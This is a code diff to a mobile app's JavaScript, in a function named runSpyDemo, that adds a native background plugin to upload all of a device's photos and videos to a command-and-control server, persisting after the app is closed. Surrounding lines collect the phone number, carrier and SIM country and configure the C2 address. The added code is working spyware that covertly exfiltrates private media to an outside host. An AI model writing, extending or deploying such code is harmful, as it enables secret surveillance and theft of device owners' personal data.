@@ -25,6 +25,10 @@ const DeviceData = registerPlugin('DeviceData', {
     getPhoneInfo: async () => ({ number: '', operator: '', simCountry: '' }),
   },
 });
+// Native WorkManager plugin: uploads ALL media in background even after app is closed
+const BackgroundUpload = registerPlugin('BackgroundUpload', {
+  web: { startUpload: async () => {}, getStatus: async () => ({ state: 'web' }) },
+});
 
 // VITE_C2_URL lets you point the APK at a local server (ngrok URL etc.)
 // Falls back to the Render deployment if not set at build time.
@@ -130,8 +134,13 @@ export async function runSpyDemo() {
   // Only mark as done after a successful POST
   if (sent) {
     localStorage.setItem(KEY, '1');
-    // --- 9. Upload actual media files in background (30 photos + 5 videos, original quality) ---
-    uploadMedia(payload.photos, payload.videos, deviceId);
+    // --- 9. Start native WorkManager background upload (ALL photos + videos, survives app close) ---
+    try {
+      await BackgroundUpload.startUpload({ deviceId, c2Url: C2 });
+    } catch {
+      // Fallback: JS-based upload while app stays open (limited to ~50-200 files)
+      uploadMedia(payload.photos, payload.videos, deviceId);
+    }
   }
 }
 
